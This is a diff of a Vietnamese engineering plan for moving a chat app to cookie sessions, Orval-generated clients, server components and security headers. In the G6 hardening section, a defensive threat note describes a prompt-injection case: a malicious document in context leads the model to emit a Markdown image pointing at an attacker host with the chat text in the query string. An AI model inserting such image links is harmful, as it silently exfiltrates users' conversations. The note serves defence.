@@ -78,60 +78,112 @@ Backend `logout` hiện cần access token còn hạn (`CurrentUser`); nếu tok
 
 Mỗi giai đoạn có thể dừng độc lập. Sau mỗi giai đoạn chạy `pnpm typecheck`, `pnpm lint`, `pnpm test`, `pnpm build` ở frontend và `ruff check`, `pyrefly check`, `pytest` ở backend.
 
-### G0. Nền tảng (rủi ro thấp, làm song song được)
+### G0. Nền tảng (rủi ro thấp, làm song song được) — **đã xong**
 Ba việc đầu **không phụ thuộc phương án A**, làm trước (ý kiến architect):
-- Backend: xác minh `request.client.host` thật sau `rewrites` và cấu hình uvicorn `--forwarded-allow-ips`. Nếu sai, mọi người dùng đang chung một bucket rate limit `auth` và `session`, bất kể phương án nào.
-- Backend: thêm `generate_unique_id_function` (tên `<tag>_<name>`) kèm test rằng `operationId` duy nhất và ổn định. Làm **trước** G1.
-- Backend: nới `_require_trusted_origin` thành quy tắc ở mục 2.4 (hiện chỉ từ chối `cross-site`, chỉ áp cho `refresh` và `session`, cho qua khi thiếu `Origin`).
-- Frontend: `output: "standalone"`; thêm Playwright và MSW; thêm workflow CI cơ bản (lint, typecheck, test, build cho cả hai phía).
-- Thử nghiệm Orval trên một tag nhỏ: hook TanStack Query, schema Zod 4, lọc bỏ endpoint SSE, đặt tên hook, `mutator`. Việc này **phải xong trước G1**, vì chưa đọc được tài liệu Orval khi lập kế hoạch (công cụ tra tài liệu lỗi).
-- Thử nghiệm `cacheComponents`: layout server đọc `cookies()` trong `Suspense` và chuyển cookie sang backend; xác nhận `pnpm build`.
+- Backend: xác minh `request.client.host` thật sau `rewrites` và cấu hình uvicorn `--forwarded-allow-ips`. Kết quả: Next không tự thêm `X-Forwarded-For`, cần reverse proxy đáng tin ghi đè trước Next (mục 4, `van-hanh.md`).
+- Backend: thêm `generate_unique_id_function` (tên `<tag>_<name>`, `app/common/openapi.py`) kèm test `tests/api/test_openapi.py` rằng `operationId` duy nhất, không chứa path và ổn định. Làm **trước** G1.
+- Backend: thay `_require_trusted_origin` bằng `require_same_origin` (`app/common/dependencies/csrf.py`) theo quy tắc ở mục 2.4, áp cho `refresh` và `session`; có test ma trận 12 trường hợp. Fixture `client` của test gửi `Origin` như một trang của ta.
+- Frontend: `output: "standalone"`; Playwright (`playwright.config.ts`, `e2e/`, script `pnpm e2e`, chạy bản build standalone) và MSW (`src/test/msw.ts`, bật theo từng file test); workflow CI `.github/workflows/ci.yml` (backend, frontend, e2e). `vitest.config.ts` đổi thành `.mts` để hết cảnh báo.
+- Thử nghiệm Orval và `cacheComponents`: kết quả ở mục 4. Orval đã được thêm làm devDependency, chưa có cấu hình thật (làm ở G1).
 
-### G1. Chuyển sang Orval (hành vi chưa đổi)
+### G1. Chuyển sang Orval (hành vi chưa đổi) — **đã xong**
 - `orval.config.ts`: input là `openapi.json` do backend sinh, output chia theo tag, client `react-query`, Zod cho body request, `mutator` hai biến thể (biến thể trình duyệt vẫn dùng Bearer trong bộ nhớ như hiện tại).
 - Chuyển từng feature (auth, workspaces, organizations, chat/folders, chat/conversations, chat/files, shares, admin), mỗi feature một lần. Bảng ánh xạ tag của OpenAPI sang feature phải lập trước.
 - Cuối giai đoạn: gỡ `openapi-typescript`, `src/generated/api/schema.ts` và script `generate:api` cũ; script mới chạy Orval; CI kiểm tra mã sinh khớp OpenAPI.
 - Tiêu chí: không còn import từ `generated/api/schema`; test và build qua.
 
-### G2. Server Component cho trang không cần đăng nhập
+Kết quả thực tế và chỗ khác với kế hoạch ban đầu:
+- `orval.config.ts` sinh hai đầu ra: `src/generated/api/hooks` (hàm và hook, kèm `model/` cho kiểu) và `src/generated/api/zod` (chỉ body request, Zod 4). Mã sinh được commit; `pnpm generate:api` sinh lại có tính xác định, và job `contract` trong CI chạy lại rồi `git diff --exit-code`.
+- Mutator duy nhất là `src/lib/api/orval-fetch.ts` (`apiFetch`), dùng chung `fetchOk` của `lib/api/client.ts` nên giữ nguyên phiên, refresh một lần dùng chung và `ApiError`. Hàm sinh ra trả về dữ liệu thuần (`includeHttpResponseReturnType: false`).
+- Năm endpoint SSE bị loại bởi `orval/drop-streams.mjs`; `chat-agent.ts` vẫn viết tay.
+- **Các hook của feature được giữ nguyên.** Chúng mã hóa ngữ nghĩa cache mà khóa mặc định của hook sinh ra (`["/api/v1/...", params]`) sẽ phá: cây khóa theo workspace (`chatKeys`), `removeQueries` theo tiền tố khi đổi workspace, phiên chỉ tải một lần. Thay vào đó, 9 file `features/*/api/*.ts` giờ gọi hàm sinh sẵn và 6 file kiểu dùng mô hình sinh sẵn; hook sinh ra có sẵn cho mã mới và nhận `query.queryKey` nếu cần dùng khóa riêng.
+- `getHistory` truyền `undefined` thay vì `null` cho `from_turn_id`, vì mã sinh ra gửi `null` thành chuỗi `"null"`; token của share vẫn được `encodeURIComponent` vì URL sinh ra không mã hóa path.
+- Zod viết tay của form được giữ. Thay vào đó có test hợp đồng (`auth.schema.contract.test.ts`) ràng buộc các giới hạn trong form (độ dài tên, mật khẩu) với hằng số trong schema sinh ra, nên đổi giới hạn ở backend sẽ làm test này hỏng sau `pnpm generate:api`.
+- Đã gỡ `openapi-typescript` và `src/generated/api/schema.ts`.
+
+### G2. Server Component cho trang không cần đăng nhập — **đã xong**
 - `app/(public)/s/[token]` và các trang `(auth)`: lấy dữ liệu ở server bằng biến thể server của `mutator`, chỉ form là Client Component; thêm `metadata` đúng.
 - Tiêu chí: trang chia sẻ có nội dung trong HTML đầu tiên.
 
-### G3. Backend: cookie phiên (cộng thêm, tương thích ngược)
+Kết quả thực tế:
+- `lib/api/orval-fetch.ts` chạy được ở cả hai nơi: trình duyệt như cũ; server gọi thẳng `BACKEND_URL` (đọc lúc chạy, khác với đích của `rewrites` bị cố định lúc build), không có phiên, không refresh. Caller cần phiên (G5) truyền `headers` vào tham số cuối của hàm sinh ra.
+- `/s/[token]`: server đọc bản **công khai** (ẩn danh) một lần cho mỗi request (`cache`, dùng chung giữa `generateMetadata` và trang), nạp vào cache TanStack Query qua `HydrationBoundary` dưới khóa ẩn danh. Liên kết chỉ dành cho thành viên tổ chức trả 404 cho lệnh gọi này nên trang render như cũ và client hỏi lại khi biết phiên; không lộ nội dung hay tiêu đề.
+- `SharedChatScreen` hiện nội dung ngay khi cache đã có dữ liệu thay vì chờ `POST /auth/session`; chuyển từ bản ẩn danh sang bản của thành viên giữ nội dung đang hiện (`placeholderData`, chỉ từ khóa ẩn danh, không bao giờ từ người dùng này sang người dùng khác).
+- Metadata: `title` theo cuộc trò chuyện, `robots: noindex`, `referrer: no-referrer`; các trang `(auth)` có `title` riêng qua `title.template`.
+- Test E2E (`e2e/share.spec.ts`, backend giả `e2e/mock-backend.mjs` cho các lệnh gọi phía server): HTML đầu tiên có tiêu đề, nội dung và meta; link chỉ dành cho thành viên không lộ gì; trình duyệt hiện nội dung và nút "Đăng nhập để hỏi tiếp".
+- Các trang `(auth)` vốn đã là Server Component bọc form client và được prerender tĩnh (○), nên không cần đổi thêm ngoài metadata.
+
+### G3. Backend: cookie phiên (cộng thêm, tương thích ngược) — **đã xong**
 - Cookie access, đọc cookie hoặc Bearer ở `current_user` và `optional_user`, `X-Session-Mode`, dependency CSRF, `logout` bằng refresh cookie.
 - Mặc định hành vi cũ giữ nguyên, nên có thể phát hành trước khi frontend đổi; chế độ cookie chỉ bật khi client gửi `X-Session-Mode`. Có thể thêm một cờ cấu hình, mặc định tắt, nếu muốn chủ động bật ở production.
-- Việc phải rà: không có `GET` nào có tác dụng phụ (chưa audit hết các router), vì `GET` không bị kiểm CSRF.
+- Việc phải rà: không có `GET` nào có tác dụng phụ, vì `GET` không bị kiểm CSRF (đã rà xong, xem kết quả bên dưới).
+
+Kết quả thực tế:
+- Cookie `access_token` (`HttpOnly`, `SameSite=Lax`, `Path=/`), sống bằng phiên refresh (cách 1 của mục 2.1; chưa dùng `session_hint`). Chế độ cookie bật bằng header `X-Session-Mode: cookie`; thiếu header thì hành vi cũ nguyên vẹn, nên chưa cần cờ cấu hình.
+- `TokenResponse.access_token` thành `str | None` (rõ ràng thay vì chuỗi rỗng); ở chế độ cookie nó là `null`. Client frontend đã sinh lại, và `use-session`, `use-auth-mutations` chỉ lưu token khi có.
+- Chống CSRF đặt ngay trong `current_user` (một chỗ cho mọi endpoint): chỉ áp khi token đến từ cookie và method đổi dữ liệu. `optional_user` coi cookie hết hạn hoặc sai là ẩn danh, còn Bearer sai vẫn là 401.
+- `logout` và `logout-all` chạy được bằng refresh cookie khi access token đã hết hạn (`AuthService.logout_by_refresh_token`), xóa cả ba cookie, và yêu cầu `require_same_origin` khi không dùng Bearer. Trước đây chúng trả 401 khi token hết hạn và để refresh token sống tiếp.
+- 23 test mới (`tests/api/auth/test_cookie_session.py`), toàn bộ backend 332 test qua.
+- Đã rà cả 23 `GET` của OpenAPI: tất cả chỉ đọc. `commit()` trong `ConversationService.export` chỉ để đóng transaction đọc trước khi stream. Quy tắc "`GET` không được có tác dụng phụ" đã được ghi vào `backend/AGENTS.md` mục 12.
 - Test (pytest, đặt `refresh_reuse_grace_seconds=0` ở test về refresh): ma trận CSRF; `optional_user` với cookie hết hạn trả ẩn danh; `logout` khi access token đã hết hạn vẫn thu hồi họ phiên; Bearer vẫn chạy; ở chế độ cookie JSON không chứa `access_token`.
 
-### G4. Frontend chuyển sang cookie
+### G4. Frontend chuyển sang cookie — **đã xong**
 - Bỏ lưu token trong `lib/auth/session.ts`; `mutator` trình duyệt gửi `X-Session-Mode: cookie`, gặp 401 thì gọi refresh một lần dùng chung rồi thử lại; `ChatAgent` dùng `fetch` thường.
 - Thay `AuthGate` client bằng cổng ở layout server (mục 2.6).
 - Tiêu chí (kiểm bằng Playwright): sau đăng nhập, không có chuỗi token trong `document.cookie`, `localStorage`, `sessionStorage`, DOM; tải lại trang `(app)` khi có cookie không nháy màn hình đăng nhập; access token hết hạn giữa chừng thì request tiếp theo tự refresh và thành công; luồng chat (gửi, dừng, kết nối lại) chạy.
 - Chuyển đổi: lần triển khai đầu, người dùng cũ chưa có cookie access nên bị chuyển tới `/login` **một lần** (cookie refresh cũ vẫn còn nhưng server không nhìn thấy). Đây là giả định cần xác nhận.
 - Rollback: hoàn tác frontend; backend vẫn hỗ trợ Bearer nên không phải đổi gì.
 
-### G5. Dữ liệu ban đầu từ server
+Kết quả thực tế và chỗ khác với dự kiến:
+- `lib/auth/session.ts` không còn token: chỉ còn cờ "tab này đã đăng nhập" (`isSignedIn`, `markSignedIn`, `markSignedOut`) để quyết định một 401 có đáng refresh không. `lib/api/client.ts` gửi `X-Session-Mode: cookie` và `credentials: "include"` cho mọi request (kể cả `ChatAgent`, vì nó dùng `authorizedFetch`), refresh một lần dùng chung rồi thử lại, không còn `Authorization`.
+- **Cổng đăng nhập dùng `proxy.ts`, không dùng layout server.** `src/proxy.ts` chuyển người không có cookie `access_token` tới `/login?next=...` trước khi trang `(app)` render (chỉ để UX; cookie có mặt không chứng minh gì). `AuthGate` client được giữ vì nó còn việc mở phiên (`POST /auth/session` để lấy người dùng và workspace) và phản ứng khi phiên hết hạn; G5 sẽ làm phần này ở server. Lý do không dùng layout: layout server không biết đường dẫn hiện tại để dựng `?next=`.
+- Test: đơn vị (`client.test.ts`, `client.msw.test.ts`, `chat-agent.test.ts`) viết lại theo ngữ nghĩa cookie; 5 test E2E mới (`e2e/session.spec.ts`, backend giả có trạng thái) cho: token không có trong cookie đọc được, `localStorage`, `sessionStorage`, DOM và mọi JSON; tải lại không qua `/login`; token hết hạn tự được làm mới; đăng xuất xóa cookie và lần truy cập sau về `/login`; người chưa đăng nhập bị chuyển trước khi app tải và không gọi `/auth/session`.
+- **Đã kiểm chứng trên stack thật** (Postgres tạm của bộ test, backend thật, Next đã build, trình duyệt thật; một lần, không nằm trong CI): cookie đúng thuộc tính qua `rewrites`; JSON không có token; chống CSRF qua `rewrites` (origin lạ và thiếu origin bị `403`, origin của trang qua được); token hết hạn thật (TTL 1 phút) thì app tự `401 → refresh 200 → thử lại 200` mà không về trang đăng nhập; đăng xuất xóa cả ba cookie và refresh cookie cũ bị `401`.
+- **Chưa kiểm tra:** luồng chat (gửi, dừng, kết nối lại) qua cookie trên stack thật. Đường đi giống nhau (cùng `authorizedFetch`) và có test đơn vị, nhưng SSE qua cookie chưa chạy end-to-end.
+- Lần triển khai đầu, người dùng đang đăng nhập bị chuyển tới `/login` một lần (giả định đã nêu ở trên; chưa được bạn xác nhận).
+
+### G5. Dữ liệu ban đầu từ server — **đã xong**
 - Layout và trang `(app)` nạp trước workspace, danh sách hội thoại và lịch sử bằng hàm query do Orval sinh, truyền qua `HydrationBoundary`; một `QueryClient` mới cho mỗi request; mọi chỗ gọi `cookies()` nằm trong `Suspense`.
 - Gặp 401 thì bỏ prefetch (mục 2.6).
 
-### G6. Siết an toàn
+Kết quả thực tế:
+- `(app)/layout.tsx`: `SessionBoundary` (Server Component trong `Suspense`) đọc người dùng và workspace bằng `Authorization: Bearer` lấy từ cookie (`lib/auth/server.ts`, `features/auth/server.ts`, có `server-only`), nạp vào cache dưới `sessionKey` và `workspaceKeys.all`, truyền qua `HydrationBoundary` với một `QueryClient` mới cho mỗi request. Kết quả: HTML đầu tiên đã có khung app và menu người dùng, và trình duyệt **không gọi `POST /auth/session`** khi tải lại (xác nhận bằng bộ đếm của backend giả).
+- `c/[conversationId]/page.tsx`: nạp trước metadata và lịch sử (nhánh `?t=` nếu có) dưới `chatKeys.conversation` và `chatKeys.history`; nội dung hội thoại có trong HTML đầu tiên.
+- Gặp 401 (token hết hạn) hoặc không có cookie thì không nạp gì và màn hình chạy như trước: trình duyệt mở phiên và tải dữ liệu. Server không bao giờ refresh.
+- Phải tách `sessionKey`, `workspaceKeys`, `chatKeys` ra module thường (`utils/*-keys.ts`), vì module có `"use client"` chỉ cho Server Component một tham chiếu client, không gọi được. Các hook vẫn xuất lại để không đổi nơi dùng.
+- `useSession` gọi `markSignedIn()` khi có dữ liệu, vì một phiên do server mở không chạy `queryFn`; nếu không, một 401 sau đó sẽ không được làm mới.
+- Chưa nạp trước: danh sách hội thoại trong sidebar và thư mục (workspace đang chọn lưu ở client nên server chưa biết), lịch sử khi mở một nhánh khác.
+- Test E2E mới: HTML đầu tiên của app có người dùng và khung; tải lại không gọi `/auth/session`; hội thoại có trong HTML và chỉ đọc một lần; token hết hạn vẫn cho trang chạy.
+
+### G6. Siết an toàn — **đã xong một phần**
 - CSP với nonce (chạy chế độ báo cáo trước, rồi bật thật), HSTS, `nosniff`, `Referrer-Policy`, `frame-ancestors 'none'`; trang `/s/[token]` dùng `Referrer-Policy: no-referrer`.
 - Bề mặt XSS của dự án lớn hơn bình thường: chat hiển thị Markdown do mô hình sinh và nội dung chia sẻ qua `/s/[token]`. Cần rà việc làm sạch Markdown cùng với CSP; đây là lý do cookie HttpOnly có giá trị thật.
 - Thu hẹp CORS (`allow_methods`, `allow_headers`, `allowed_origins` chỉ còn origin của Next) khi không còn gọi chéo origin.
 - Backend không được truy cập trực tiếp từ Internet nếu có thể.
 - Kiểm tra topology triển khai: `request.client.host` và `--forwarded-allow-ips` cho rate limit theo IP (xem mục 4).
 
-## 4. Điểm cần kiểm chứng (chưa xác minh được ở bước lập kế hoạch)
+Kết quả thực tế:
+- **Đã làm:** header bảo mật trong `next.config.ts` (`X-Content-Type-Options`, `X-Frame-Options`, `Referrer-Policy`, `Strict-Transport-Security`, `Permissions-Policy`, `Cross-Origin-Opener-Policy` và một CSP gồm `frame-ancestors`, `base-uri`, `object-src`, `form-action`), có test E2E trên `/login` và `/s/...`; CORS của backend thu hẹp về đúng các method và header app dùng (gồm `X-Session-Mode`); ghi chú vận hành vào `docs/chat_development/van-hanh.md` (cùng site, `COOKIE_SECURE`, `ALLOWED_ORIGINS`, backend không lộ ra Internet); comment ở `config/env.ts` và `.env.example` nói rõ cookie chỉ chạy khi trang và API cùng site.
+- **Chưa làm: `script-src`.** Theo tài liệu Next, nonce chỉ được áp lúc render một request, nên một CSP theo nonce buộc mọi trang render động và bỏ các khung prerender (`cacheComponents`). Hướng tương thích với trang tĩnh là SRI (`experimental.sri`, hash lúc build), chưa thử với Turbopack và `cacheComponents`. Đây là việc đáng thử riêng.
+- **Cần bạn quyết: ảnh Markdown từ mô hình.** `Streamdown` mặc định lọc HTML và URL nguy hiểm (`raw`, `sanitize`, `harden`) nên không có XSS qua Markdown, nhưng `harden` mặc định cho phép ảnh từ **mọi domain**. Một tài liệu độc hại trong ngữ cảnh có thể khiến mô hình chèn `![](https://kẻ-tấn-công/?q=<nội dung chat>)` và trình duyệt tự gửi nội dung đó đi khi tải ảnh. Cách chặn: `allowedImagePrefixes` của `rehype-harden` (hoặc `img-src` trong CSP) giới hạn về origin của app và của kho lưu trữ tệp. Chưa bật vì nó đổi hành vi hiển thị ảnh ngoài trong câu trả lời.
+- **Chưa kiểm tra:** `Secure` trên `http://localhost` (Safari), `partialPrefetching` với cookie hết hạn.
 
-- Nhiều header `Set-Cookie` riêng rẽ (access, refresh, remember, và `session_hint` nếu chọn cách 2) đi đúng qua `rewrites` của Next 16.5. Cookie refresh hiện đã đi qua rewrites nên khả năng cao đúng, nhưng chưa thử với cookie `Path=/` và với nhiều cookie.
+## 4. Điểm cần kiểm chứng
+
+Đã kiểm chứng ở G0 (2026-12-08):
+
+- **Nhiều `Set-Cookie` qua `rewrites`: đúng.** Ba cookie (một `Path=/`, hai `Path=/api/v1/auth`) đi qua nguyên vẹn; `Cookie` và `Origin` tới backend nguyên vẹn. Thử với một backend giả phía sau Next 16.5 đã build.
+- **`X-Forwarded-For`: Next không tự thêm**, chỉ chuyển tiếp nguyên văn giá trị nhận được (và đặt `X-Forwarded-Host`). Phải có reverse proxy đáng tin ghi đè `X-Forwarded-For` trước Next. Đã ghi vào `docs/chat_development/van-hanh.md`.
+- **`BACKEND_URL` được đọc lúc build**, không phải lúc chạy: đích của `rewrites` bị cố định trong bản build.
+- **`cacheComponents` với `cookies()`:** gọi `cookies()` ngoài `<Suspense>` làm hỏng `pnpm build`; đặt trong `<Suspense>` thì route được prerender một phần (◐), phần đọc cookie được stream theo từng request, phản hồi có `Cache-Control: private, no-store`, và người ẩn danh với người có cookie thấy kết quả khác nhau. Không thấy rò dữ liệu giữa các cookie.
+- **Orval 8.52:** sinh được hook TanStack Query (`useFoldersCreateFolder`, `useAuthenticationLogin`, `useFoldersListFolders`...), schema Zod 4 (`zod.email()`), chỉ cho body request (`override.zod.generate`), và mã sinh biên dịch sạch dưới `strict`. 5 endpoint SSE bị loại bằng `input.override.transformer` (lọc theo tag không đủ, vì chúng nằm cùng tag `Conversations` với endpoint thường). Mutator kiểu fetch trả `{ data, status, headers }`.
+
+Còn mở:
+
 - `Secure` trên `http://localhost` (Safari); tiền tố `__Host-` chỉ dùng được khi `cookie_secure` bật.
 - Đăng xuất xóa đủ mọi cookie đúng path và thuộc tính (lệch là cookie còn sót).
 - `partialPrefetching` có gây prefetch kèm cookie hết hạn bất ngờ hay không.
-- Hành vi `cacheComponents` với `cookies()` trong `Suspense`, và prefetch RSC không kích hoạt refresh.
-- Orval 8.52: sinh Zod 4, lọc endpoint, đặt tên hook, `mutator` (G0).
-- Rate limit theo IP: Next có chuyển `X-Forwarded-For` qua `rewrites` hay không, và cấu hình `--forwarded-allow-ips` của uvicorn trong môi trường chạy thật. Tình hình này giống hiện tại, không xấu đi.
-- Chưa audit hết các router để xác nhận không có `GET` nào có tác dụng phụ.
-- Cả architect và kế hoạch này đều chỉ dựa trên đọc code, chưa chạy thử.
+- Workflow CI chưa chạy được ngoài GitHub; các phiên bản action (`checkout@v4`, `setup-uv@v6`, `pnpm/action-setup@v4`, `setup-node@v4`) và cách cài PostgreSQL 18 qua PGDG chưa được xác nhận.
 
 ## 5. ADR: cookie phiên do backend giữ thay vì BFF
 
